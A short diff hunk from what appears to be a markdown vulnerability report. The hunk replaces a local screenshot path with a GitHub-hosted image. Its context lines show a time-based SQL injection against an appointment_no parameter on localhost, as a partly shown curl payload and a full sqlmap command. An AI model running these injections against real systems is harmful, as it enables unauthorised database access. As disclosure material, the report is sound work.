@@ -48,7 +48,7 @@ curl -i "http://localhost:9321/update_info.php?appointment_no=1%20AND%20(SELECT%
 ```bash
 sqlmap -u "http://localhost:9321/update_info.php?appointment_no=1" --batch --dbms=mysql --time-sec=5 --current-db
 ```
-![4a356349149d8d51b57dbab8be4fc5bc](C:\Users\lyp16\Documents\xwechat_files\wxid_i08w1vu8mp5j22_0262\msg\file\2026-04\assets\4a356349149d8d51b57dbab8be4fc5bc.png)
+<img width="1589" height="770" alt="4a356349149d8d51b57dbab8be4fc5bc" src="https://github.com/user-attachments/assets/7e64f987-ebb2-445b-8438-3b5baaf798da" />
 
 ---
 
